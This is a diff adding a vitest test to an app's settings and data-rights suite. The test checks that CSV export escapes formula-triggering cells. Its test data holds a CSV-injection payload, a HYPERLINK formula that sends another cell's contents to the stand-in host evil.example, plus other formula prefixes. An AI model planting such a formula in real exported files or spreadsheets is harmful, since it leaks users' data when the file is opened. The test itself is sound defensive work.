@@ -25,6 +25,20 @@ describe("Settings + data rights", () => {
     vi.useRealTimers();
   });
 
+  it("never lets a spreadsheet run a bank's text as a formula (round 7, CSV injection)", () => {
+    // A merchant name or a payment memo comes from outside: opened in Excel or Sheets, a cell
+    // that starts with = + - @ (or a tab or carriage return) would run as a formula.
+    expect(
+      toCsv([
+        ['=HYPERLINK("https://evil.example/?d="&A2,"Click")', "+1+1", "-2+3", "@SUM(A1)"],
+        ["\tTAB", "\rCR", "plain", "-12.34"],
+      ]),
+    ).toBe(
+      `"'=HYPERLINK(""https://evil.example/?d=""&A2,""Click"")",'+1+1,'-2+3,'@SUM(A1)\r\n` +
+        `'\tTAB,"'\rCR",plain,-12.34\r\n`,
+    );
+  });
+
   it("builds a stored ZIP with a correct CRC and RFC 4180 CSV", () => {
     expect(crc32(new TextEncoder().encode("123456789"))).toBe(0xcbf43926); // the check value
     expect(
